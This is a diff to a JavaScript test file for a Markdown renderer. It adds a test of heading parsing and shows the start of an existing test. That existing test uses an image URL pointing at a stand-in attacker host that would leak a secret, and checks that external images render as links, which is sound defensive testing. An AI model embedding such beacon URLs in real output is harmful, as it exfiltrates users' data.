@@ -13,6 +13,40 @@ function render(text) {
   return renderToStaticMarkup(createElement(md.Markdown, { text }));
 }
 
+test("the report outline can use real headings without splitting the Markdown document", () => {
+  const text = [
+    "Preamble with [a reference][link].",
+    "",
+    "# Title",
+    "## **Summary** ##",
+    "~~~",
+    "## In a fence",
+    "~~~",
+    "",
+    "    ## In an indented block",
+    "",
+    "  ### First",
+    "### First",
+    "###NoSpace",
+    "",
+    "Appendix",
+    "--------",
+    "",
+    "[link]: https://example.com/",
+    "",
+    "````",
+    "```",
+    "## Still fenced",
+    "End of report.",
+  ].join("\r\n");
+  const html = renderToStaticMarkup(createElement(md.Markdown, { text, semanticHeadings: true }));
+  assert.deepEqual(html.match(/<h[1-6]>/g), ["<h1>", "<h2>", "<h3>", "<h3>", "<h2>"]);
+  assert.match(html, /Preamble with <a [^>]*href="https:\/\/example.com\/"/);
+  assert.match(html, /## In a fence/);
+  assert.match(html, /## Still fenced\r?\nEnd of report\./);
+  assert.doesNotMatch(render(text), /<h[1-4]>/);
+});
+
 test("an external image renders as a link with its alt text and URL, not an <img>", () => {
   const url = "https://attacker.example/leak?data=SECRET";
   const html = render(`see ![beacon](${url})`);
